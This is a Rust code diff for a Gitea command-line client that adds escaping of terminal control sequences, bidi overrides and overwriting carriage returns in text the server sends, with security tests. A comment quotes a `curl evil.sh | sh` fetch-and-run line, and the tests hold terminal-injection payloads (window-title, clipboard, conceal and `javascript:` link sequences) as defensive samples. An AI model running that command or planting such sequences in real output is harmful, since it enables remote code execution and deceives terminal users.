@@ -32,6 +32,70 @@ use super::tty::Term;
 /// vertical rule is the box drawing we are avoiding.
 const GUTTER: usize = 2;
 
+/// One cell of a [`Table`] row. There is no default: every row says, cell by cell, what it holds,
+/// because a name and a sentence are defanged differently.
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub enum Cell {
+    /// An identifier the server or the user chose: a branch, a tag, a login, a repository, a
+    /// label's name. Every control and every joiner is escaped, so two names that read the same
+    /// are the same name ([`defang_line`]).
+    Name(String),
+    /// Text a person wrote to be read: a title, a description. Controls, bidi overrides and line
+    /// separators are escaped, but the joiners and marks prose needs (emoji, Persian, an RLM in
+    /// Hebrew) are kept ([`defang_prose_line`]).
+    Prose(String),
+    /// What gea drew: [`super::color::paint`]ed or hyperlinked around text that was itself
+    /// defanged first (as `render::state_cell` and `render::chip` do). Written as it is.
+    Drawn(String),
+}
+
+impl Cell {
+    /// A [`Cell::Name`].
+    pub fn name(text: impl Into<String>) -> Self {
+        Self::Name(text.into())
+    }
+
+    /// A [`Cell::Prose`].
+    pub fn prose(text: impl Into<String>) -> Self {
+        Self::Prose(text.into())
+    }
+
+    /// A cell gea styled itself. Its text must already be defanged: only gea's own SGR and OSC 8
+    /// sequences belong in it.
+    pub fn drawn(text: impl Into<String>) -> Self {
+        Self::Drawn(text.into())
+    }
+
+    /// The cell as it is shown on `term`: defanged as its kind is, or what gea drew. The one
+    /// way to read a cell for display.
+    pub fn shown(&self, term: &Term) -> String {
+        match self {
+            Self::Name(text) => defang_cell(text, term, defang_line),
+            Self::Prose(text) => defang_cell(text, term, defang_prose_line),
+            Self::Drawn(drawn) => drawn.clone(),
+        }
+    }
+
+    /// The cell's content exactly as given, the server's text not defanged. Never for display:
+    /// only for a test, or for machine output, which is not drawn for a terminal.
+    pub fn raw_unsafe(&self) -> &str {
+        match self {
+            Self::Name(s) | Self::Prose(s) | Self::Drawn(s) => s,
+        }
+    }
+}
+
+/// A text cell as the table shows it, defanged by `defang`. On a terminal every control is in
+/// caret notation, so a tab or a newline is visible. Piped, a tab, a newline or a carriage
+/// return is a space, as the TSV a script splits has always had it, and only the rest of the
+/// controls (an escape, a BEL, a bidi override) are escaped.
+fn defang_cell(text: &str, term: &Term, defang: fn(&str) -> String) -> String {
+    if term.tty || !text.contains(['\t', '\n', '\r']) {
+        return defang(text);
+    }
+    defang(&text.replace(['\t', '\n', '\r'], " "))
+}
+
 /// A space-padded (TTY) or TAB-separated (piped) table.
 ///
 /// Cells may already contain ANSI escapes — `{{tablerow (autocolor .state) .title}}` produces
@@ -62,27 +126,36 @@ impl Table {
         self
     }
 
-    /// A row of text the server sent (names, subjects, contexts), every cell [`defang_line`]d.
+    /// A row, each cell saying what it holds: a [`Cell::Name`] or a [`Cell::Prose`] is defanged
+    /// on the way in, as its kind is (see [`defang_cell`]), and a [`Cell::Drawn`] is kept.
     ///
-    /// The constructor for a row of untrusted text: anything a user other than the reader chose
-    /// reaches the terminal through here, so an escape sequence in a commit author's name cannot
-    /// retitle the window. A cell styled on purpose (a coloured state) needs [`Table::row`].
-    pub fn text_row<I, S>(&mut self, cells: I) -> &mut Self
+    /// There is no default: a `String` or `&str` is not a cell, so every row decides, cell by
+    /// cell, whether it holds a name or prose ([`Table::name_row`] for a row of names alone).
+    /// Whatever the server sent cannot reach the terminal raw: no escape sequence in a commit
+    /// author's name retitles the window, no SGR in a title hides it, and a newline or tab
+    /// cannot forge a row or a column of the TSV a script splits. A cell gea coloured itself (a
+    /// state, a label chip) is passed as [`Cell::drawn`], from text defanged before it was
+    /// painted.
+    ///
+    /// Widths are measured on the defanged text, so an escaped cell lines up like any other.
+    pub fn row<I, S>(&mut self, cells: I) -> &mut Self
+    where
+        I: IntoIterator<Item = S>,
+        S: Into<Cell>,
+    {
+        let term = self.term;
+        self.rows.push(cells.into_iter().map(|c| c.into().shown(&term)).collect());
+        self
+    }
+
+    /// [`Table::row`] for a row of names alone (every cell a [`Cell::Name`]): the call site's
+    /// way of saying no cell in it is prose.
+    pub fn name_row<I, S>(&mut self, cells: I) -> &mut Self
     where
         I: IntoIterator<Item = S>,
         S: AsRef<str>,
     {
-        self.rows.push(cells.into_iter().map(|c| defang_line(c.as_ref())).collect());
-        self
-    }
-
-    pub fn row<I, S>(&mut self, cells: I) -> &mut Self
-    where
-        I: IntoIterator<Item = S>,
-        S: Into<String>,
-    {
-        self.rows.push(cells.into_iter().map(Into::into).collect());
-        self
+        self.row(cells.into_iter().map(|c| Cell::name(c.as_ref())))
     }
 
     /// The `Showing N of M` hook.
@@ -280,48 +353,217 @@ fn fit(natural: &[usize], total: usize) -> Vec<usize> {
 /// Text a user chose that is printed as **one line**, a table cell or a detail value (a name, a
 /// subject, a check's context): every control character, `\t`, `\n` and `\r` included, becomes
 /// caret notation. A newline in a cell would forge a row of its own, and a tab a column, in
-/// exactly the TSV a script splits. [`Table::text_row`] uses this; a plain [`Table::row`] (and so
-/// `Emit::detail`) does not, so its caller defangs any server text it passes.
+/// exactly the TSV a script splits. [`Table::row`] (and so `Emit::detail`) applies it to every
+/// text cell; a [`Cell::Drawn`] must be built from text that went through it first.
 pub fn defang_line(text: &str) -> String {
     escape(text, Keep::Nothing)
 }
 
-/// Text a user chose that is printed as a **block** (a diff, a whole commit or tag message):
-/// control characters become caret notation, but `\t`, `\n` and `\r` survive, because a diff of
-/// a file containing tabs has to remain one, and none of the three can reprogram a terminal.
+/// [`defang_line`] for prose on one line (a title, a description in a cell): every control is
+/// escaped, `\t`, `\n` and `\r` included, and so are the bidi embeddings, overrides, isolates
+/// and line separators, but the marks a writer means are kept ([`gitea_core::text::unprintable_in_prose`]):
+/// the joiners of an emoji sequence or a Persian word, an RLM in Hebrew, a zero-width space.
+pub fn defang_prose_line(text: &str) -> String {
+    escape(text, Keep::ProseLine)
+}
+
+/// Text a user chose that is printed as a **block** (a diff, a whole commit or tag message, a
+/// description): control characters become caret notation, but `\t` and `\n` survive, and `\r`
+/// does as part of a `\r\n` line ending, because a diff of a file containing tabs has to remain
+/// one. A `\r` of its own does not: it returns the cursor to the start of the line, so what
+/// follows it overwrites what came before.
 pub fn defang_block(text: &str) -> String {
     escape(text, Keep::Layout)
+}
+
+/// [`defang_block`] for text on its way to a program rather than a terminal (a diff in a pipe
+/// or a file): a carriage return is kept wherever it is, because it is part of the bytes the
+/// reader wants (`git apply` reads a lone one as content), and only a terminal would act on it.
+/// Every other control is escaped as [`defang_block`] escapes it.
+pub fn defang_block_for_pipe(text: &str) -> String {
+    escape(text, Keep::LayoutAndCr)
+}
+
+/// One line (no line ending) as a terminal shows it after a program wrote it with carriage
+/// returns, each `\r`-separated segment written from the first column over the ones before it,
+/// or `None` when that would hide anything but blanks.
+///
+/// A progress line that redraws over spaces, or over the same text (`Building...` then
+/// `Building... done`), shows as it ended. One that would cover different text is not
+/// overprinted at all: `curl evil.sh | sh\r# ok, nothing to see here` must not read as the
+/// harmless line alone, so the caller shows every segment, each `\r` as `^M`.
+pub fn overprint(line: &str) -> Option<String> {
+    if !line.contains('\r') {
+        return Some(line.to_owned());
+    }
+    let mut shown: Vec<char> = Vec::new();
+    for segment in line.split('\r') {
+        for (column, c) in segment.chars().enumerate() {
+            match shown.get_mut(column) {
+                Some(slot) if *slot == c || slot.is_whitespace() => *slot = c,
+                Some(_) => return None,
+                None => shown.push(c),
+            }
+        }
+    }
+    Some(shown.into_iter().collect())
 }
 
 /// Which harmless control characters survive [`escape`].
 #[derive(Debug, Clone, Copy, PartialEq, Eq)]
 enum Keep {
-    /// None: the text is one cell.
+    /// None: the text is one name.
     Nothing,
-    /// `\t`, `\n`, `\r`: the text is a block with its own layout.
+    /// None, but the marks prose keeps: the text is one line of prose.
+    ProseLine,
+    /// `\t`, `\n`, and `\r` before `\n`: the text is a block with its own layout.
     Layout,
+    /// `\t`, `\n` and every `\r`: a block on its way to a program, not a terminal.
+    LayoutAndCr,
 }
 
 /// [Unprintable](gitea_core::text::unprintable) characters escaped as a printed command escapes
 /// them (C0 and DEL as `^X`, the rest as `\u{..}`): visible, harmless, and reversible by eye.
 /// `keep` spares the layout characters of a block.
 fn escape(text: &str, keep: Keep) -> String {
-    let dangerous = |c: char| match (c, keep) {
-        ('\t' | '\n' | '\r', Keep::Layout) => false,
-        (c, Keep::Layout | Keep::Nothing) => gitea_core::text::unprintable(c),
+    let dangerous = |c: char, next: Option<char>| match (c, keep) {
+        ('\t' | '\n', Keep::Layout | Keep::LayoutAndCr) | ('\r', Keep::LayoutAndCr) => false,
+        ('\r', Keep::Layout) => next != Some('\n'),
+        // A name (one cell, one line) shows every mark and joiner; prose and a block keep them.
+        (c, Keep::Nothing) => gitea_core::text::unprintable(c),
+        (c, Keep::Layout | Keep::LayoutAndCr | Keep::ProseLine) => {
+            gitea_core::text::unprintable_in_prose(c)
+        }
     };
-    if !text.chars().any(dangerous) {
-        return text.to_owned();
-    }
-    let mut out = String::with_capacity(text.len() + 8);
-    for c in text.chars() {
-        if dangerous(c) {
-            gitea_core::text::push_escaped(&mut out, c);
-        } else {
+    let mut chars = text.chars().peekable();
+    let mut out: Option<String> = None;
+    let mut at = 0;
+    while let Some(c) = chars.next() {
+        let unsafe_here = dangerous(c, chars.peek().copied());
+        if unsafe_here {
+            let out = out.get_or_insert_with(|| {
+                let mut s = String::with_capacity(text.len() + 8);
+                s.push_str(&text[..at]);
+                s
+            });
+            gitea_core::text::push_escaped(out, c);
+        } else if let Some(out) = out.as_mut() {
             out.push(c);
         }
+        at += c.len_utf8();
     }
-    out
+    out.unwrap_or_else(|| text.to_owned())
+}
+
+/// A body as a terminal shows it: without a leading byte-order mark, which a file saved by
+/// some editors starts with and a terminal would draw as nothing or as a box. Only for a
+/// terminal: into a pipe or a file a body is its exact bytes.
+pub fn without_bom(text: &str) -> &str {
+    text.strip_prefix('\u{feff}').unwrap_or(text)
+}
+
+/// Text on its way to a terminal, with every control that could reprogram it shown instead:
+/// the last line of defence behind [`defang_line`] and [`defang_block`], applied to everything
+/// a command's human view writes (see `cmd::support::Emit`).
+///
+/// What gea itself draws survives: an SGR sequence (`ESC [ … m`, colour and weight), an OSC 8
+/// hyperlink (`ESC ] 8 ; … ESC \`), and a block's layout, as [`defang_block`] keeps it. Any other
+/// escape sequence (a window title, the clipboard, a cursor move, a screen clear), any other
+/// control character, and the bidi overrides, isolates and line separators are escaped, so server
+/// text a renderer forgot to defang cannot retitle the window, move the cursor, clear the screen
+/// or reach the clipboard.
+///
+/// **It does not catch an SGR or an OSC 8 hyperlink in server text**: those are the sequences gea
+/// draws, and by the time text reaches here the two cannot be told apart. What stops them is
+/// defanging at the source: [`Table::row`] defangs every name and prose cell as it is added (a
+/// cell gea styled is a [`Cell::Drawn`]), and so every detail value, and each free-form view
+/// ([`defang_line`], [`defang_block`]) the server text it prints.
+pub fn inert(text: &str) -> std::borrow::Cow<'_, str> {
+    let mut out = String::new();
+    let mut copied = 0; // `text[..copied]` is in `out` (or needed no change)
+    let mut i = 0;
+    let mut changed = false;
+    while i < text.len() {
+        let rest = &text[i..];
+        let Some(c) = rest.chars().next() else { break };
+        if c == '\x1b'
+            && let Some(len) = drawn_sequence(&text[i..])
+        {
+            i += len;
+            continue;
+        }
+        let next = rest[c.len_utf8()..].chars().next();
+        let keep = match c {
+            '\t' | '\n' => true,
+            '\r' => next == Some('\n'),
+            c => !gitea_core::text::unprintable_in_prose(c),
+        };
+        if !keep {
+            out.push_str(&text[copied..i]);
+            gitea_core::text::push_escaped(&mut out, c);
+            copied = i + c.len_utf8();
+            changed = true;
+        }
+        i += c.len_utf8();
+    }
+    if !changed {
+        return std::borrow::Cow::Borrowed(text);
+    }
+    out.push_str(&text[copied..]);
+    std::borrow::Cow::Owned(out)
+}
+
+/// The length of the escape sequence `seq` starts with when it is one gea draws: an SGR whose
+/// parameters are ones gea sets ([`gea_sgr`]), or an OSC 8 hyperlink to an http(s) target (or
+/// the empty one that closes a link), then the `ESC \` terminator.
+fn drawn_sequence(seq: &str) -> Option<usize> {
+    if let Some(params) = seq.as_bytes().strip_prefix(b"\x1b[") {
+        let n = params.iter().take_while(|b| b.is_ascii_digit() || **b == b';').count();
+        let params = std::str::from_utf8(&params[..n]).ok()?;
+        return (seq.as_bytes().get(2 + n) == Some(&b'm') && gea_sgr(params)).then_some(2 + n + 1);
+    }
+    // An http(s) link, or the empty target that closes one: gea's own are percent-encoded to
+    // printable ASCII. A control (an ESC that is not the terminator, a BEL) ends the match, and
+    // the sequence is escaped.
+    let body = seq.strip_prefix("\x1b]8;")?;
+    let n: usize = body.chars().take_while(|c| !c.is_control()).map(char::len_utf8).sum();
+    let (_params, target) = body[..n].split_once(';')?;
+    let gea_target = target.is_empty()
+        || ((target.starts_with("https://") || target.starts_with("http://"))
+            && target.bytes().all(|b| b.is_ascii_graphic()));
+    (gea_target && body[n..].starts_with("\x1b\\")).then_some(4 + n + 2)
+}
+
+/// Whether `params` (an SGR's, between `ESC [` and `m`) sets only what gea draws: reset, bold,
+/// dim, italic, underline and their resets, the 16 foreground colours and the default, and a
+/// 256-colour or 24-bit foreground. Never conceal, blink, reverse or strike-through.
+fn gea_sgr(params: &str) -> bool {
+    if params.is_empty() {
+        return true;
+    }
+    let mut parts = params.split(';').map(str::parse::<u16>);
+    while let Some(p) = parts.next() {
+        match p {
+            Ok(0..=4 | 22..=24 | 39 | 30..=37 | 90..=97) => {}
+            Ok(38) => match parts.next() {
+                Some(Ok(5)) => {
+                    if !matches!(parts.next(), Some(Ok(0..=255))) {
+                        return false;
+                    }
+                }
+                Some(Ok(2)) => {
+                    for _ in 0..3 {
+                        if !matches!(parts.next(), Some(Ok(0..=255))) {
+                            return false;
+                        }
+                    }
+                }
+                _ => return false,
+            },
+            _ => return false,
+        }
+    }
+    true
 }
 
 #[cfg(test)]
@@ -334,10 +576,125 @@ mod tests {
         assert_eq!(super::defang_block("a\n\u{2066}b"), "a\n\\u{2066}b");
     }
 
-    /// A block keeps its layout (`\t`, `\n`) and loses the rest of the controls.
+    /// **Security.** Bug this prevents: the output filter letting any SGR through, so a conceal
+    /// (`8`) or a blink (`5`) a renderer forgot to defang hid or flashed text, and any OSC 8
+    /// target, so a link could point at `file:` or a `javascript:` URL. Only the styles gea
+    /// draws (reset, bold, dim, italic, underline, the 16 colours and 24-bit foreground) and
+    /// http(s) links pass; anything else is shown.
+    #[test]
+    fn inert_keeps_only_the_sequences_gea_draws() {
+        for kept in [
+            "\x1b[0m",
+            "\x1b[m",
+            "\x1b[1m",
+            "\x1b[2m",
+            "\x1b[3m",
+            "\x1b[4m",
+            "\x1b[22m",
+            "\x1b[39m",
+            "\x1b[31m",
+            "\x1b[92m",
+            "\x1b[1;32m",
+            "\x1b[38;2;1;2;3m",
+            "\x1b[38;5;9m",
+            "\x1b]8;;https://git.example.org/o/r\x1b\\",
+            "\x1b]8;;http://h/x\x1b\\",
+            "\x1b]8;;\x1b\\",
+        ] {
+            assert_eq!(inert(kept), kept, "{kept:?}");
+        }
+        for shown in [
+            "\x1b[8m",
+            "\x1b[5m",
+            "\x1b[1;8m",
+            "\x1b[7m",
+            "\x1b[38;2;1;2m",
+            "\x1b]8;;file:///etc/passwd\x1b\\",
+            "\x1b]8;;javascript:alert(1)\x1b\\",
+        ] {
+            assert!(!inert(shown).contains('\x1b'), "{shown:?} -> {:?}", inert(shown));
+        }
+    }
+
+    #[test]
+    fn a_name_never_keeps_a_joiner() {
+        // **Security.** Bug this prevents: a branch name such as alef, ZWNJ, lam printing as
+        // alef-lam, a different name a reader cannot tell apart. A name (one line: a cell, a
+        // confirmation, a printed command) shows every joiner; only prose and body text keep
+        // them.
+        let name = "\u{627}\u{200c}\u{644}";
+        assert_eq!(defang_line(name), "\u{627}\\u{200c}\u{644}");
+        assert_eq!(gitea_core::text::escape_unprintable(name), "\u{627}\\u{200c}\u{644}");
+        assert_eq!(defang_block(name), name);
+    }
+
+    /// Bug this prevents: prose and body text escaping the marks a writer put there: an RLM in
+    /// a Hebrew title, a zero-width space in a long URL, a word joiner, a BOM. Prose, a block
+    /// and the output filter keep them; a name still escapes each one.
+    #[test]
+    fn prose_and_blocks_keep_marks_and_invisibles() {
+        let text = "\u{5e9}\u{5dc}\u{5d5}\u{5dd}\u{200f} 1 2 a\u{200b}b\u{2060}c\u{feff}d\u{200e}";
+        assert_eq!(defang_prose_line(text), text);
+        assert_eq!(defang_block(text), text);
+        assert_eq!(inert(text), text);
+        assert!(defang_line(text).contains("\\u{200f}"));
+        // A joiner prose keeps anywhere: it reorders nothing.
+        assert_eq!(defang_prose_line("main\u{200d}"), "main\u{200d}");
+        assert_eq!(defang_line("main\u{200d}"), "main\\u{200d}");
+    }
+
+    /// A block keeps its layout (`\t`, `\n`, `\r\n`) and loses the rest of the controls, a
+    /// `\r` that would overwrite its line included.
     #[test]
     fn a_block_keeps_its_layout() {
         assert_eq!(defang_block("a\tb\nc\x1b"), "a\tb\nc^[");
+        assert_eq!(defang_block("crlf\r\nfake\rreal\r"), "crlf\r\nfake^Mreal^M");
+        assert_eq!(defang_block("é\x1bü"), "é^[ü");
+    }
+
+    /// **Security.** Bug this prevents: an SGR in a value the server sent passing into a table
+    /// as styling, which the output filter lets through because gea draws SGR too: a conceal
+    /// hides the rest of the row, a colour fakes a state. Text cells are defanged as they are
+    /// added; only a cell gea drew keeps its sequences.
+    #[test]
+    fn a_text_cell_cannot_style_the_table() {
+        let term = Term { color: true, ..Term::tty(80) };
+        let mut t = Table::new(&term);
+        t.name_row(["x\x1b[8mhidden\x1b]8;;https://evil.example\x1b\\link".to_owned()]);
+        t.row([Cell::drawn("\x1b[32mopen\x1b[0m")]);
+        let out = t.render_to_string();
+        assert!(out.contains("x^[[8mhidden^[]8;;https://evil.example^[\\link"), "{out:?}");
+        assert!(out.contains("\x1b[32mopen\x1b[0m"), "{out:?}");
+    }
+
+    /// Bug this prevents: a cell measured before it was defanged, so the `^G` it grew on the
+    /// way out pushed every later column of its row out of line.
+    #[test]
+    fn a_defanged_cell_lines_up() {
+        let mut t = Table::new(&Term::tty(80));
+        t.name_row(["a\x07b", "x"]);
+        t.name_row(["abcd", "y"]);
+        let out = t.render_to_string();
+        let columns: Vec<usize> = out.lines().map(|l| l.find(['x', 'y']).unwrap()).collect();
+        assert_eq!(columns[0], columns[1], "{out}");
+    }
+
+    /// **Security.** Bug this prevents: server text a renderer forgot to defang reprogramming
+    /// the terminal from a human view. What gea draws itself (colour, a hyperlink, a block's
+    /// lines) survives the last line of defence; every other control is shown, not obeyed.
+    #[test]
+    fn only_what_gea_draws_reaches_the_terminal() {
+        let drawn = "\x1b[1mbold\x1b[0m \x1b[38;5;196mred\x1b[0m \
+                     \x1b]8;;https://git.example.org/o/r\x1b\\link\x1b]8;;\x1b\\\r\n\ttab\n";
+        assert!(matches!(inert(drawn), std::borrow::Cow::Borrowed(_)), "{:?}", inert(drawn));
+        assert_eq!(
+            inert("t\x1b]0;owned\x07\x1b[2J\x1b[1Aé\u{202e}x\rover\x1b"),
+            "t^[]0;owned^G^[[2J^[[1Aé\\u{202e}x^Mover^["
+        );
+        // A hyperlink whose target holds a control is not one gea drew.
+        assert_eq!(inert("\x1b]8;;a\x07b\x1b\\"), "^[]8;;a^Gb^[\\");
+        // Nor is a title or clipboard OSC dressed with a ST terminator.
+        assert_eq!(inert("\x1b]52;c;eA==\x1b\\"), "^[]52;c;eA==^[\\");
     }
 
     use super::*;
@@ -348,9 +705,9 @@ mod tests {
     #[test]
     fn a_text_row_cell_cannot_forge_a_row_or_reprogram_the_terminal() {
         let mut t = Table::new(&Term::piped());
-        t.text_row(["1", "alice\nforged\trow\u{1b}]0;x\u{7}"]);
+        t.name_row(["1", "alice\nforged\trow\u{1b}]0;x\u{7}"]);
         let out = t.render_to_string();
-        assert_eq!(out, "1\talice^Jforged^Irow^[]0;x^G\n");
+        assert_eq!(out, "1\talice forged row^[]0;x^G\n");
         assert_eq!(defang_line("1.0\u{202E}exe.\u{200B}"), "1.0\\u{202e}exe.\\u{200b}");
         assert_eq!(defang_line("a\u{2028}b\u{061C}"), "a\\u{2028}b\\u{61c}");
     }
@@ -358,9 +715,9 @@ mod tests {
     fn sample(term: &Term) -> Table {
         let mut t = Table::new(term);
         t.headers(["NUMBER", "STATE", "TITLE"]);
-        t.row(["1", "open", "add the thing"]);
+        t.name_row(["1", "open", "add the thing"]);
         // The empty middle cell is the interesting one: TSV must keep it as an empty field.
-        t.row(["22", "", "fix the other thing"]);
+        t.name_row(["22", "", "fix the other thing"]);
         t
     }
 
@@ -395,9 +752,9 @@ mod tests {
     #[test]
     fn unicode_columns_align() {
         let mut t = Table::new(&Term::tty(80));
-        t.row(["日本語", "x"]);
-        t.row(["ab", "y"]);
-        t.row(["🚀🚀", "z"]);
+        t.name_row(["日本語", "x"]);
+        t.name_row(["ab", "y"]);
+        t.name_row(["🚀🚀", "z"]);
         let out = t.render_to_string();
         let starts: Vec<usize> = out
             .lines()
@@ -415,7 +772,7 @@ mod tests {
     fn narrow_terminal_shrinks_the_widest_column() {
         let mut t = Table::new(&Term::tty(30));
         t.headers(["NUMBER", "TITLE"]);
-        t.row(["1", "a title that is far too long to fit in thirty columns"]);
+        t.name_row(["1", "a title that is far too long to fit in thirty columns"]);
         let out = t.render_to_string();
         for line in out.lines() {
             assert!(display_width(line) <= 30, "{line:?} is {} wide", display_width(line));
@@ -430,7 +787,7 @@ mod tests {
     fn piped_output_is_never_truncated() {
         let long = "x".repeat(400);
         let mut t = Table::new(&Term { tty: false, width: 20, ..Term::default() });
-        t.row([long.clone()]);
+        t.name_row([long.clone()]);
         assert_eq!(t.render_to_string(), format!("{long}\n"));
     }
 
@@ -439,7 +796,17 @@ mod tests {
     #[test]
     fn tsv_cells_cannot_contain_a_tab_or_newline() {
         let mut t = Table::new(&Term::piped());
-        t.row(["a\tb", "c\nd"]);
+        t.name_row(["a\tb", "c\nd\r\ne\x1b]0;x\x07"]);
+        // Piped, a tab or a line break is a space, as a script splitting the TSV has always
+        // read it; only what could act on a terminal is escaped.
+        assert_eq!(t.render_to_string(), "a b\tc d  e^[]0;x^G\n");
+        // On a terminal every control is shown.
+        let mut t = Table::new(&Term::tty(80));
+        t.name_row(["a\tb"]);
+        assert_eq!(t.render_to_string(), "a^Ib\n");
+        // A cell gea drew is not defanged, and still cannot split the row.
+        let mut t = Table::new(&Term::piped());
+        t.row([Cell::drawn("a\tb"), Cell::drawn("c\nd")]);
         assert_eq!(t.render_to_string(), "a b\tc d\n");
     }
 
@@ -448,7 +815,7 @@ mod tests {
     #[test]
     fn tsv_strips_escapes() {
         let mut t = Table::new(&Term::piped());
-        t.row(["\x1b[32mopen\x1b[0m"]);
+        t.row([Cell::drawn("\x1b[32mopen\x1b[0m")]);
         assert_eq!(t.render_to_string(), "open\n");
     }
 
@@ -472,7 +839,7 @@ mod tests {
         for width in [1usize, 2, 3, 4, 5] {
             let mut t = Table::new(&Term::tty(width));
             t.headers(["AAAA", "BBBB", "CCCC"]);
-            t.row(["1111", "2222", "3333"]);
+            t.name_row(["1111", "2222", "3333"]);
             let out = t.render_to_string();
             assert!(!out.is_empty());
         }
